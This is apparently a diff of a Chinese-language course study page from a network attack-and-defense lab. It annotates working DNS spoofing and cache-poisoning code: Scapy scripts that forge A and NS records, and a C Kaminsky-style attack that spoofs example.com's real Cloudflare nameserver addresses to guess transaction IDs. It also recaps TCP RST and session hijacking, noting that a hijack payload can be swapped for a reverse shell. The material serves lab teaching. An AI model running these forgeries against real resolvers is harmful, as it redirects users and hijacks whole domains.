   <ul class="source-lines"><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab12-tcp-ip-attacks/code/rst_auto.py#L15-L25" target="_blank" rel="noopener">L15–25</a><strong>嗅探后立刻发 RST</strong>：<code>sniff</code> 等客户端→服务器的包；<code>seq = pkt[TCP].seq + len(pkt[TCP].payload)</code>；再 <code>TCP(sport=pkt[TCP].sport, dport=23, flags="R", seq=seq)</code> 发送。</li></ul>
   <div class="source-take"><strong>读完要能说：</strong>RST 的 seq 过期会导致失败：自动版把观察到的 seq 加上 payload 长度，避免手工常量过期。</div>
-</article>
+</article></details>
   <div class="source-exam"><strong>读完要能说：</strong>SYN Flood：大量随机源 SYN 不完成握手。RST：flags="R"，四元组 + 窗口内 seq。劫持：flags="PA"，seq=pkt.seq+len(payload)，ack=pkt.ack，payload 可换成反向 shell 命令。</div>
   <div class="source-day-link"><a href="index.html?date=2026-12-31">打开这一天的学习计划 ↗</a></div>
 </section>
@@ -282,6 +734,241 @@
   </div>
   <p class="source-group-lead">先区分本地与远程：本地是直接抢答/投毒本地 DNS；远程是猜 txid，用 referral（ancount=0, aa=0, Authority NS）投毒。</p>
   
+<div class="deep-section">
+  <h3 class="deep-title">逐行语法 / 参数拆解</h3>
+  <p class="deep-intro">先把 DNS 报文头和记录字段认熟，再读本地三个脚本与远程 <code>attack.c</code>。关键记忆：<code>qr=1</code> 才是应答；<code>id</code> 必须与查询相同；<code>ancount</code>、<code>nscount</code> 是各区的记录条数；<code>DNSRR</code> 的 <code>rrname</code>、<code>type</code>、<code>rdata</code>、<code>ttl</code> 分别是什么。</p>
+
+  <div class="sr-table-wrap"><table class="sr-param-table">
+  <thead><tr><th>字段 / 参数</th><th>含义</th><th>在本题里为什么这样设</th></tr></thead>
+  <tbody>
+  <tr><td><code>DNS(id=...)</code></td><td>DNS 报文头的 16 位事务 ID。</td><td>查询方用 id 把响应和查询配对；本地任务必须 <code>id=pkt[DNS].id</code>；远程攻击要猜它。</td></tr>
+  <tr><td><code>qr</code></td><td>0 = 查询，1 = 响应。</td><td>伪造应答必须是 1；查询是 Scapy 抓到的 pkt 原值。</td></tr>
+  <tr><td><code>aa</code></td><td>Authoritative Answer，权威应答。</td><td>本地直接骗用户时设为 1；远程 referral 必须 <code>aa=0</code>，BIND 9.16 才当作委派信息处理。</td></tr>
+  <tr><td><code>rd</code></td><td>Recursion Desired，期望递归查询。</td><td>响应里通常 <code>rd=0</code>；本地 DNS 自己发查询时才需要递归请求。</td></tr>
+  <tr><td><code>qdcount/ancount/nscount/arcount</code></td><td>Question / Answer / Authority / Additional 四个区的记录数量。</td><td>伪造 Answer 时 <code>ancount=1</code>；伪造 NS 委派时 <code>nscount=1</code>；referral 时 <code>ancount=0, nscount=1</code>。</td></tr>
+  <tr><td><code>qd=DNSQR(qname=...)</code></td><td>Question 区：要查询的域名，<code>qname</code> 字段。</td><td>要回用户正在查的域名；本地任务可以用 <code>pkt[DNS].qd</code> 原样带回。</td></tr>
+  <tr><td><code>DNSRR(rrname=..., type=..., rdata=..., ttl=...)</code></td><td>一条资源记录 RR：<code>rrname</code>=记录属于哪个名字；<code>type</code>=A（IPv4 地址）或 NS（域名服务器）；<code>rdata</code>=记录数据；<code>ttl</code>=可缓存秒数。</td><td>假 A：<code>type="A", rdata=FAKE_IP</code>；假 NS：<code>type="NS", rdata="ns.attacker32.com"</code>；<code>ttl=259200</code>=3 天，让投毒停留更久。</td></tr>
+  <tr><td><code>IP(...) / UDP(...) / DNS(...)</code></td><td>Scapy 用 <code>/</code> 从 IP 到 UDP 再到 DNS 叠层；<code>pkt[IP]</code>、<code>pkt[UDP]</code>、<code>pkt[DNS]</code> 取对应层。</td><td>DNS 查询/响应通常走 UDP 53；<code>pkt[IP].dst</code> 等用点号取字段。</td></tr>
+  <tr><td><code>UDP(sport=53, dport=f)</code></td><td>UDP 源端口/目的端口。</td><td>客户端的查询目标端口是 53；响应目的端口要填回查询方的临时源端口 <code>sport</code>。</td></tr>
+  <tr><td><code>chksum=0</code></td><td>IP/UDP 校验和字段设为 0（占位）。</td><td>构造模板时源 IP 还会被 C 程序改；等真正发送前由内核重算（三层）或由 <code>attack.c</code> 自己重算（二层）。</td></tr>
+  </tbody></table></div>
+
+  <h4 class="deep-h">spoof_dns_task1.py · 第 19–48 行：只骗用户机</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab13-dns-spoofing/code/spoof_dns_task1.py 第 19–48 行"><pre><code><span class="sn">  19</span>def spoof_dns(pkt):
+<span class="sn">  20</span>    # pkt 是 user -&gt; 10.9.0.53:53 的查询包
+<span class="sn">  21</span>    if DNS in pkt and pkt[DNS].qd is not None \
+<span class="sn">  22</span>            and b&quot;www.example.com&quot; in pkt[DNS].qd.qname:
+<span class="sn">  23</span>        print(&quot;[+] 嗅到查询: id=%d  %s:%d -&gt; %s:%d&quot;
+<span class="sn">  24</span>              % (pkt[DNS].id, pkt[IP].src, pkt[UDP].sport,
+<span class="sn">  25</span>                 pkt[IP].dst, pkt[UDP].dport))
+<span class="sn">  26</span>
+<span class="sn">  27</span>        # 源/目的地址对调：冒充 DNS 服务器回给用户
+<span class="sn">  28</span>        ip  = IP(src=pkt[IP].dst, dst=pkt[IP].src)
+<span class="sn">  29</span>        udp = UDP(sport=53, dport=pkt[UDP].sport)
+<span class="sn">  30</span>
+<span class="sn">  31</span>        # Answer 段：假的 A 记录
+<span class="sn">  32</span>        ans = DNSRR(rrname=pkt[DNS].qd.qname, type=&quot;A&quot;,
+<span class="sn">  33</span>                    ttl=259200, rdata=FAKE_IP)
+<span class="sn">  34</span>
+<span class="sn">  35</span>        # DNS 头：id 必须与查询相同；qr=1 表示应答；aa=1 表示权威
+<span class="sn">  36</span>        dns = DNS(id=pkt[DNS].id, aa=1, rd=0, qr=1,
+<span class="sn">  37</span>                  qdcount=1, ancount=1, nscount=0, arcount=0,
+<span class="sn">  38</span>                  qd=pkt[DNS].qd, an=ans)
+<span class="sn">  39</span>
+<span class="sn">  40</span>        send(ip / udp / dns, verbose=0)
+<span class="sn">  41</span>        print(&quot;[+] 已伪造应答 -&gt; %s:%d  答案 %s&quot;
+<span class="sn">  42</span>              % (pkt[IP].src, pkt[UDP].sport, FAKE_IP))
+<span class="sn">  43</span>
+<span class="sn">  44</span>
+<span class="sn">  45</span># 只嗅探 user 发出的查询（不关心 DNS 服务器自己发出的查询）
+<span class="sn">  46</span>sniff(iface=IFACE,
+<span class="sn">  47</span>      filter=&quot;udp and src host 10.9.0.5 and dst port 53&quot;,
+<span class="sn">  48</span>      prn=spoof_dns)</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>IFACE = "br-xxxxxxxxxxxx"</code></td><td>要嗅探/发送的网桥接口名；实际运行要先用 <code>ip -br addr</code> 查 10.9.0.0/24 的网桥名替换。</td><td>占位符不是可用的网卡名；写错 sniff 抓不到包或 send 失败。</td></tr><tr><td><code>FAKE_IP = "1.2.3.4"</code></td><td>想让用户解析到的假 IPv4。</td><td>1.2.3.4 是示例伪地址，不是目标；重点看它被放进哪个字段。</td></tr><tr><td><code>def spoof_dns(pkt)</code></td><td>回调函数：sniff 每抓到一包就调用它，pkt 是抓到的包对象。</td><td>不是手动调；由第 48 行 <code>prn=spoof_dns</code> 注册。</td></tr><tr><td><code>DNS in pkt</code></td><td>测试 pkt 是否有 DNS 层；<code>in</code> 判断层是否存在。</td><td>过滤非 DNS 包，避免对别的协议取错字段。</td></tr><tr><td><code>pkt[DNS].qd is not None</code></td><td>DNS 问题区是否有内容；<code>is not None</code> 判断不为 Python None。</td><td>避免对空问题区访问 qname。</td></tr><tr><td><code>b"www.example.com" in pkt[DNS].qd.qname</code></td><td><code>qname</code> 是 bytes 类型，所以用 bytes 字面量 <code>b"..."</code> 做子串查找。</td><td>只骗指定域名；lib 里用户 dig 的就是 www.example.com。</td></tr><tr><td><code>IP(src=pkt[IP].dst, dst=pkt[IP].src)</code></td><td>构造应答 IP 层，源地址=原查询目的（本地 DNS 10.9.0.53），目的地址=原查询源（用户 10.9.0.5）；<code>pkt[IP].dst</code> 是字段读取。</td><td>要冒充 DNS 服务器回给用户；源/目的必须与查询相反。</td></tr><tr><td><code>UDP(sport=53, dport=pkt[UDP].sport)</code></td><td>应答 UDP 层：源端口 53（DNS 服务端口），目的端口=用户查询时的临时源端口。</td><td>只换 IP 不够，UDP 端口也必须互换；用户系统才会把包交给发出查询的 socket。</td></tr><tr><td><code>DNSRR(rrname=pkt[DNS].qd.qname, type="A", ttl=259200, rdata=FAKE_IP)</code></td><td>构造一条 Answer：记录所有者=查询域名，类型 A（IPv4 地址），值是假 IP，TTL 3 天。</td><td>让用户收到一个看起来正常的 A 记录。</td></tr><tr><td><code>DNS(id=pkt[DNS].id, aa=1, rd=0, qr=1, qdcount=1, ancount=1, nscount=0, arcount=0, qd=pkt[DNS].qd, an=ans)</code></td><td>构造 DNS 报文头和各区：同事务 ID、qr=1、aa=1、1 个 question、1 个 answer，问题区原样带回。</td><td>事务 ID 不同会被丢弃；<code>qdcount</code> 必须和 <code>qd</code> 的数量一致。</td></tr><tr><td><code>send(ip / udp / dns, verbose=0)</code></td><td>三层发送这个伪造 DNS 应答。</td><td>只要它比真正 DNS 应答先到，dig 就接受；本任务只骗用户机，不进入 DNS 缓存。</td></tr><tr><td><code>sniff(iface=IFACE, filter="udp and src host 10.9.0.5 and dst port 53", prn=spoof_dns)</code></td><td>嗅探过滤：UDP、源地址用户 10.9.0.5、目的端口 53；<code>prn</code> 对每个匹配包调用回调。未设 <code>count</code> 所以一直抓。</td><td>只抓用户→DNS 的查询；这样不知道 DNS 出站查询也能直接抢先回用户。</td></tr></tbody></table></div>
+
+  <h4 class="deep-h">spoof_dns_task2.py · 第 20–46 行：投毒本地 DNS 的 Answer 缓存</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab13-dns-spoofing/code/spoof_dns_task2.py 第 20–46 行"><pre><code><span class="sn">  20</span>def spoof_dns(pkt):
+<span class="sn">  21</span>    # pkt 是 10.9.0.53:33333 -&gt; 权威服务器:53 的出站查询
+<span class="sn">  22</span>    if DNS in pkt and pkt[DNS].qd is not None \
+<span class="sn">  23</span>            and b&quot;www.example.com&quot; in pkt[DNS].qd.qname:
+<span class="sn">  24</span>        print(&quot;[+] 嗅到 DNS 服务器出站查询: id=%d  %s:%d -&gt; %s:%d&quot;
+<span class="sn">  25</span>              % (pkt[DNS].id, pkt[IP].src, pkt[UDP].sport,
+<span class="sn">  26</span>                 pkt[IP].dst, pkt[UDP].dport))
+<span class="sn">  27</span>
+<span class="sn">  28</span>        # 冒充权威服务器（源 = 权威服务器 IP，目的 = 本地 DNS）
+<span class="sn">  29</span>        ip  = IP(src=pkt[IP].dst, dst=pkt[IP].src)
+<span class="sn">  30</span>        udp = UDP(sport=53, dport=pkt[UDP].sport)   # dport 会是 33333
+<span class="sn">  31</span>
+<span class="sn">  32</span>        ans = DNSRR(rrname=pkt[DNS].qd.qname, type=&quot;A&quot;,
+<span class="sn">  33</span>                    ttl=259200, rdata=FAKE_IP)
+<span class="sn">  34</span>
+<span class="sn">  35</span>        dns = DNS(id=pkt[DNS].id, aa=1, rd=0, qr=1,
+<span class="sn">  36</span>                  qdcount=1, ancount=1, nscount=0, arcount=0,
+<span class="sn">  37</span>                  qd=pkt[DNS].qd, an=ans)
+<span class="sn">  38</span>
+<span class="sn">  39</span>        send(ip / udp / dns, verbose=0)
+<span class="sn">  40</span>        print(&quot;[+] 已投毒: %s -&gt; %s&quot; % (pkt[DNS].qd.qname.decode(), FAKE_IP))
+<span class="sn">  41</span>
+<span class="sn">  42</span>
+<span class="sn">  43</span># 只嗅探本地 DNS 服务器向外发出的查询
+<span class="sn">  44</span>sniff(iface=IFACE,
+<span class="sn">  45</span>      filter=&quot;udp and src host 10.9.0.53 and dst port 53&quot;,
+<span class="sn">  46</span>      prn=spoof_dns)</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>sniff(... filter="udp and src host 10.9.0.53 and dst port 53")</code></td><td>嗅探的是<strong>本地 DNS 服务器</strong> 10.9.0.53 发往上游权威服务器的出站查询，而不是用户的查询。</td><td>要骗本地 DNS 把假答案写进缓存，必须冒充上游权威服务器回复它。</td></tr><tr><td><code>ip = IP(src=pkt[IP].dst, dst=pkt[IP].src)</code></td><td>源=查询的目的（上游权威服务器），目的=查询的源（本地 DNS）。</td><td>与 Task1 的交换逻辑相同，但这次“对方”是本地 DNS。</td></tr><tr><td><code>udp = UDP(sport=53, dport=pkt[UDP].sport)</code></td><td>回给本地 DNS 的源端口 53，目的端口=本地 DNS 出站查询的源端口（实验固定 33333）。</td><td>本地 DNS 只认“发给自己的 33333 端口、来自 53 的回答”；端口要匹配。</td></tr><tr><td><code>DNS(id=pkt[DNS].id, aa=1, rd=0, qr=1, qdcount=1, ancount=1, ...)</code></td><td>与 Task1 相同的应答头，事务 ID 跟本地 DNS 的出站查询相同，1 个 Answer。</td><td>本地 DNS 认为是权威服务器回了它刚刚发的查询，于是接受并缓存。</td></tr><tr><td><code>ans = DNSRR(rrname=pkt[DNS].qd.qname, type="A", ttl=259200, rdata=FAKE_IP)</code></td><td>仍是一条指向假 IP 的 A 记录，TTL 259200 秒=3 天。</td><td>TTL 决定缓存保留多久，大 TTL 让投毒更持久；实验成功后可观察多台用户都被导向假 IP。</td></tr></tbody></table></div>
+  <p class="deep-note">Task1 和 Task2 的核心区别：Task1 嗅“用户→DNS”、回给用户；Task2 嗅“DNS→上游”、回给 DNS。前者只影响当前用户，后者写进本地递归 DNS 缓存，所有查该域的客户端都会拿到假答案。</p>
+
+  <h4 class="deep-h">spoof_dns_task3.py · 第 27–44 行：在 Authority 段投 NS</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab13-dns-spoofing/code/spoof_dns_task3.py 第 27–44 行"><pre><code><span class="sn">  27</span>        # Answer 段
+<span class="sn">  28</span>        ans = DNSRR(rrname=pkt[DNS].qd.qname, type=&quot;A&quot;,
+<span class="sn">  29</span>                    ttl=259200, rdata=FAKE_IP)
+<span class="sn">  30</span>
+<span class="sn">  31</span>        # Authority 段：把 example.com 的 NS 换成攻击者的服务器
+<span class="sn">  32</span>        ns = DNSRR(rrname=&quot;example.com&quot;, type=&quot;NS&quot;,
+<span class="sn">  33</span>                   ttl=259200, rdata=NS_NAME)
+<span class="sn">  34</span>
+<span class="sn">  35</span>        dns = DNS(id=pkt[DNS].id, aa=1, rd=0, qr=1,
+<span class="sn">  36</span>                  qdcount=1, ancount=1, nscount=1, arcount=0,
+<span class="sn">  37</span>                  qd=pkt[DNS].qd, an=ans, ns=ns)
+<span class="sn">  38</span>
+<span class="sn">  39</span>        send(ip / udp / dns, verbose=0)
+<span class="sn">  40</span>        print(&quot;[+] 已投毒: example.com 的 NS -&gt; %s&quot; % NS_NAME)
+<span class="sn">  41</span>
+<span class="sn">  42</span>
+<span class="sn">  43</span>sniff(iface=IFACE,
+<span class="sn">  44</span>      filter=&quot;udp and src host 10.9.0.53 and dst port 53&quot;,</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>ans = DNSRR(rrname=pkt[DNS].qd.qname, type="A", ttl=259200, rdata=FAKE_IP)</code></td><td>A 记录：把 www.example.com 解析到假 IP（和 Task2 一样）。</td><td>先让当前域名有一个假答案。</td></tr><tr><td><code>ns = DNSRR(rrname="example.com", type="NS", ttl=259200, rdata=NS_NAME)</code></td><td>NS 记录：<code>rrname="example.com"</code> 是 zone 名（不是 www），<code>type="NS"</code> 表示域名服务器，<code>rdata="ns.attacker32.com"</code> 是攻击者控制的 NS 名，TTL 3 天。</td><td>记录所有者用 zone 名 example.com；如果写成 www.example.com 就变成另一条不同的记录。</td></tr><tr><td><code>DNS(..., ancount=1, nscount=1, ..., an=ans, ns=ns)</code></td><td>同一 DNS 应答同时带 1 条 Answer 和 1 条 Authority 记录，<code>nscount</code> 必须与 <code>ns</code> 数量一致。</td><td>本地 DNS 会把 example.com 的 NS 委派也缓存；之后解析该域任何子域都会先去攻击者指定的 NS，整域被劫持。</td></tr></tbody></table></div>
+
+  <h4 class="deep-h">gen_dns_response.py · 第 24–40 行：远程攻击的 referral 模板</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab13-dns-spoofing/code/gen_dns_response.py 第 24–40 行"><pre><code><span class="sn">  24</span># IP 校验和置 0：C 程序会改源 IP，让内核每次发送时重算
+<span class="sn">  25</span>ip  = IP(dst=TARGET, src=&quot;1.2.3.4&quot;, chksum=0)
+<span class="sn">  26</span>udp = UDP(dport=33333, sport=53, chksum=0)   # 33333 = 本地 DNS 的固定源端口
+<span class="sn">  27</span>
+<span class="sn">  28</span>qd = DNSQR(qname=NAME)
+<span class="sn">  29</span>
+<span class="sn">  30</span># 推荐应答：没有答案，只有一条 NS 记录，aa=0
+<span class="sn">  31</span>ns = DNSRR(rrname=&quot;example.com&quot;, type=&quot;NS&quot;,
+<span class="sn">  32</span>           rdata=&quot;ns.attacker32.com&quot;, ttl=259200)
+<span class="sn">  33</span>
+<span class="sn">  34</span>dns = DNS(id=0xAAAA, aa=0, rd=0, qr=1,
+<span class="sn">  35</span>          qdcount=1, ancount=0, nscount=1, arcount=0,
+<span class="sn">  36</span>          qd=qd, ns=ns)
+<span class="sn">  37</span>
+<span class="sn">  38</span>pkt = ip / udp / dns
+<span class="sn">  39</span>with open(&quot;ip_resp.bin&quot;, &quot;wb&quot;) as f:
+<span class="sn">  40</span>    f.write(bytes(pkt))</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>NAME = "aaaaa.example.com"</code></td><td>随机 5 字母域名占位（C 程序会改前 5 个字母）。</td><td>每次换一个不存在的子域，迫使本地 DNS 向上游查询，才能进入 Kaminsky 窗口。</td></tr><tr><td><code>TARGET = "10.9.0.53"</code></td><td>伪造应答的目标=本地 DNS 服务器。</td><td>这就是要投毒的递归 DNS。</td></tr><tr><td><code>ip = IP(dst=TARGET, src = "1.2.3.4", chksum=0)</code></td><td>目的固定本地 DNS；源 IP 目前是占位 1.2.3.4，C 程序按当前 NS 地址改；<code>chksum=0</code> 让校验和留待重算。</td><td>源 IP 必须对应真正的权威服务器地址，否则本地 DNS 不会接受；模板保留可改。</td></tr><tr><td><code>udp = UDP(dport=33333, sport=53, chksum=0)</code></td><td>DNS 查询的本地 DNS 源端口 33333、DNS 源端口 53；UDP 校验和置 0。</td><td>实验里本地 DNS 的出站查询固定源端口 33333（真实世界这是随机化的安全点）；<code>chksum=0</code> 避免模板重算。</td></tr><tr><td><code>qd = DNSQR(qname=NAME)</code></td><td>问题区的查询名。</td><td>C 程序会通过偏移改前 5 个字母，所以这里先放占位。</td></tr><tr><td><code>ns = DNSRR(rrname="example.com", type="NS", rdata="ns.attacker32.com", ttl=259200)</code></td><td>推荐（referral）记录：example.com 的 NS 指向攻击者；TTL 3 天。</td><td>这条 Authority 记录会被 BIND 当作委派缓存，而不是普通答案。</td></tr><tr><td><code>DNS(id=0xAAAA, aa=0, rd=0, qr=1, qdcount=1, ancount=0, nscount=1, arcount=0, qd=qd, ns=ns)</code></td><td><code>id=0xAAAA</code> 占位事务 ID；<code>qr=1</code>、<code>ancount=0</code>（没有 Answer）、<code>nscount=1</code>（只有 Authority NS）、<code>aa=0</code>（不是权威答案，是委派）。</td><td>BIND 9.16 会忽略“带 Answer 的正向应答里附带的 Authority”；必须用 <code>ancount=0, aa=0, nscount=1</code> 的 referral 形式才能投毒。</td></tr><tr><td><code>pkt = ip / udp / dns; open("ip_resp.bin", "wb").write(bytes(pkt))</code></td><td>叠层并序列化成二进制模板文件；<code>bytes(pkt)</code> 把 Scapy 对象变成字节串。</td><td>C 程序读入这个模板，在每次发送前只改源 IP、id、qname。</td></tr></tbody></table></div>
+
+  <h4 class="deep-h">attack.c · 第 25–37、90–106 行：主循环与并发</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab13-dns-spoofing/code/attack.c 第 25–37 行"><pre><code><span class="sn">  25</span>#define MAX_FILE_SIZE      1000000
+<span class="sn">  26</span>#define SPOOF_PER_REQUEST  300
+<span class="sn">  27</span>
+<span class="sn">  28</span>/* example.com 当前的权威服务器（Cloudflare），dig NS example.com 可核对 */
+<span class="sn">  29</span>static const char *NS[] = {
+<span class="sn">  30</span>    &quot;173.245.58.162&quot;,    /* hera.ns.cloudflare.com    */
+<span class="sn">  31</span>    &quot;108.162.192.162&quot;,   /* hera.ns.cloudflare.com    */
+<span class="sn">  32</span>    &quot;172.64.32.162&quot;,     /* hera.ns.cloudflare.com    */
+<span class="sn">  33</span>    &quot;108.162.195.228&quot;,   /* elliott.ns.cloudflare.com */
+<span class="sn">  34</span>    &quot;162.159.44.228&quot;,    /* elliott.ns.cloudflare.com */
+<span class="sn">  35</span>    &quot;172.64.35.228&quot;      /* elliott.ns.cloudflare.com */
+<span class="sn">  36</span>};
+<span class="sn">  37</span>#define NS_COUNT ((int)(sizeof(NS) / sizeof(NS[0])))</code></pre></div>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab13-dns-spoofing/code/attack.c 第 90–106 行"><pre><code><span class="sn">  90</span>    while (1) {
+<span class="sn">  91</span>        char name[5];
+<span class="sn">  92</span>        for (int k = 0; k &lt; 5; k++)
+<span class="sn">  93</span>            name[k] = a[rand() % 26];
+<span class="sn">  94</span>
+<span class="sn">  95</span>        printf(&quot;attempt #%ld. request is [%.5s.example.com], txid starts at [%hu]\n&quot;,
+<span class="sn">  96</span>               ++i, name, transaction_id);
+<span class="sn">  97</span>        fflush(stdout);
+<span class="sn">  98</span>
+<span class="sn">  99</span>        send_dns_request(ip_req, n_req, name);
+<span class="sn"> 100</span>
+<span class="sn"> 101</span>        for (int j = 0; j &lt; SPOOF_PER_REQUEST; j++) {
+<span class="sn"> 102</span>            for (int n = 0; n &lt; NS_COUNT; n++)
+<span class="sn"> 103</span>                send_dns_response(ip_resp, n_resp, NS[n], name, transaction_id);
+<span class="sn"> 104</span>            transaction_id++;
+<span class="sn"> 105</span>        }
+<span class="sn"> 106</span>    }</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>#define SPOOF_PER_REQUEST 300</code></td><td>预处理器宏：每个请求发 300 轮伪造应答。</td><td>用数量换命中率：一次正确 guess 的概率很低，所以每个随机查询都发很多次；300 是实验经验值，不是协议规定。</td></tr><tr><td><code>static const char *NS[] = {{ ... }}</code></td><td>字符串指针数组，列出 example.com 当前的权威 NS 地址；<code>NS_COUNT</code> 由 <code>sizeof(NS)/sizeof(NS[0])</code> 算出。</td><td>源 IP 必须来自这些地址集合；authoritative NS 会更换，所以实验前要 <code>dig NS example.com</code> 核对，不能照抄旧讲义 IP。</td></tr><tr><td><code>srand(time(NULL))</code>（第 68 行）</td><td>用当前时间做伪随机数种子。</td><td>让每次运行生成的随机 5 字母名不同；配合 <code>rand()</code>。</td></tr><tr><td><code>char a[26] = "abcdefghijklmnopqrstuvwxyz"; name[k] = a[rand() % 26];</code></td><td><code>rand() % 26</code> 取 0–25 的索引，从字母表挑随机小写字母；循环 5 次得到 5 字母 name。</td><td>每一轮换一个不存在的子域名，绕过/撑爆缓存并触发新的上游查询。</td></tr><tr><td><code>send_dns_request(ip_req, n_req, name)</code></td><td>先把模板的问题名改成该随机 name，再发请求给本地 DNS。</td><td>让本地 DNS 发出一个新的出站查询，打开竞态窗口。</td></tr><tr><td><code>for (int j=0; j &lt; SPOOF_PER_REQUEST; j++) ... transaction_id++</code></td><td>内层重复 300 次；每次对 NS 列表里的每个地址发一个应答，<code>transaction_id</code> 自增。</td><td>并发猜 16 位 txid；发送越快、覆盖越大，越可能抢先收到正确应答。</td></tr></tbody></table></div>
+
+  <h4 class="deep-h">attack.c · 第 110–137 行：偏移 41 / 12 / 28 怎么改</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab13-dns-spoofing/code/attack.c 第 110–137 行"><pre><code><span class="sn"> 110</span>void send_dns_request(unsigned char *ip_req, int n_req, char *name)
+<span class="sn"> 111</span>{
+<span class="sn"> 112</span>    memcpy(ip_req + 41, name, 5);      /* 偏移 41：qname 的第一个标签 */
+<span class="sn"> 113</span>    send_raw_packet((char *)ip_req, n_req);
+<span class="sn"> 114</span>}
+<span class="sn"> 115</span>
+<span class="sn"> 116</span>/* 改源 IP / 问题名字 / 事务 ID，然后发出推荐型伪造应答 */
+<span class="sn"> 117</span>void send_dns_response(unsigned char *ip_resp, int n_resp,
+<span class="sn"> 118</span>                       const char *src_ip, char *name,
+<span class="sn"> 119</span>                       unsigned short transaction_id)
+<span class="sn"> 120</span>{
+<span class="sn"> 121</span>    /* 1) 源 IP（IP 头偏移 12），冒充 example.com 的权威服务器 */
+<span class="sn"> 122</span>    int ip = (int)inet_addr(src_ip);
+<span class="sn"> 123</span>    memcpy(ip_resp + 12, (void *)&amp;ip, 4);
+<span class="sn"> 124</span>
+<span class="sn"> 125</span>    /* 2) IP 校验和清 0，交给内核重算 */
+<span class="sn"> 126</span>    struct ipheader *iph = (struct ipheader *)ip_resp;
+<span class="sn"> 127</span>    iph-&gt;iph_chksum = 0;
+<span class="sn"> 128</span>
+<span class="sn"> 129</span>    /* 3) Question 里的名字（偏移 41）
+<span class="sn"> 130</span>     *    推荐应答没有 Answer 段，所以不需要再改偏移 64 */
+<span class="sn"> 131</span>    memcpy(ip_resp + 41, name, 5);
+<span class="sn"> 132</span>
+<span class="sn"> 133</span>    /* 4) 事务 ID（偏移 28），网络字节序 */
+<span class="sn"> 134</span>    unsigned short id = htons(transaction_id);
+<span class="sn"> 135</span>    memcpy(ip_resp + 28, (void *)&amp;id, 2);
+<span class="sn"> 136</span>
+<span class="sn"> 137</span>    send_raw_packet((char *)ip_resp, n_resp);</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>memcpy(ip_req + 41, name, 5)</code></td><td><code>memcpy(目的地址, 源地址, 字节数)</code>：从 name 复制 5 个字节到 <code>ip_req</code> 偏移 41 的位置。</td><td>偏移 41 是 DNS Question 的 QNAME 的 5 字母首标签起点：DNS 从 28 开始，12 字节头到 40；40 是标签长度，41 开始才是这 5 个字母。</td></tr><tr><td><code>int ip = (int)inet_addr(src_ip)</code></td><td><code>inet_addr("a.b.c.d")</code> 把点分十进制 IPv4 转成 32 位网络字节序整数；强制转 int 后 <code>memcpy(ip_resp+12, &amp;ip, 4)</code> 写到 IP 头源地址。</td><td>IP 头里源地址在偏移 12（0 版本/IHL、1 TOS、2–3 长度、4–5 ID、6–7 分片、8 TTL、9 协议、10–11 校验和，随后 12–15 源地址）。</td></tr><tr><td><code>iph-&gt;iph_chksum = 0</code></td><td>把 IPv4 头校验和清 0。</td><td>源 IP 改了，旧校验和不再匹配；让内核（三层）或稍后的 <code>ip_csum()</code>（二层）重算。</td></tr><tr><td><code>memcpy(ip_resp + 41, name, 5)</code></td><td>和请求一样改 5 字母 qname。</td><td>应答里的 Question 必须和请求完全一致，本地 DNS 才会匹配。</td></tr><tr><td><code>unsigned short id = htons(transaction_id)</code></td><td><code>htons</code> = host to network short：把 16 位整数从主机字节序（x86 小端）转成网络字节序（大端）；<code>unsigned short</code> 是 16 位。</td><td>DNS 事务 ID 在报文里是 2 字节网络序；<code>memcpy(ip_resp+28, &amp;id, 2)</code> 写到偏移 28（20 IP + 8 UDP=28，DNS 头首字段）。</td></tr><tr><td><code>send_raw_packet(ip_resp, n_resp)</code></td><td>把改好的模板包发出去。</td><td>函数在第 208 行；会根据是否传入网卡走二层或三层。</td></tr></tbody></table></div>
+  <p class="deep-note"><strong>为什么没有“偏移 64”：</strong>旧版攻击可能在一个带 Answer 的模板里改答案数据；现在生成的是 referral，<code>ancount=0</code>，根本没有 Answer 段，所以少了那个字段。你只要改 12（源 IP）、28（txid）、41（qname）这 3 处。</p>
+
+  <h4 class="deep-h">attack.c · 第 208–247 行：三层 vs 二层发送</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab13-dns-spoofing/code/attack.c 第 208–247 行"><pre><code><span class="sn"> 208</span>void send_raw_packet(char *buffer, int pkt_size)
+<span class="sn"> 209</span>{
+<span class="sn"> 210</span>    if (g_pkt &gt;= 0) {
+<span class="sn"> 211</span>        static unsigned char frame[2048];
+<span class="sn"> 212</span>        struct ipheader *ip = (struct ipheader *)buffer;
+<span class="sn"> 213</span>
+<span class="sn"> 214</span>        /* ★ 二层发送绕过了 IP 层，IP/UDP 校验和都得自己算，否则对端内核直接丢弃 */
+<span class="sn"> 215</span>        ip-&gt;iph_chksum = 0;
+<span class="sn"> 216</span>        ip-&gt;iph_chksum = ip_csum((unsigned char *)buffer, ip-&gt;iph_ihl * 4);
+<span class="sn"> 217</span>
+<span class="sn"> 218</span>        unsigned char *udp = (unsigned char *)buffer + ip-&gt;iph_ihl * 4;
+<span class="sn"> 219</span>        udp[6] = 0; udp[7] = 0;
+<span class="sn"> 220</span>        unsigned short uc = udp_csum((unsigned char *)buffer);
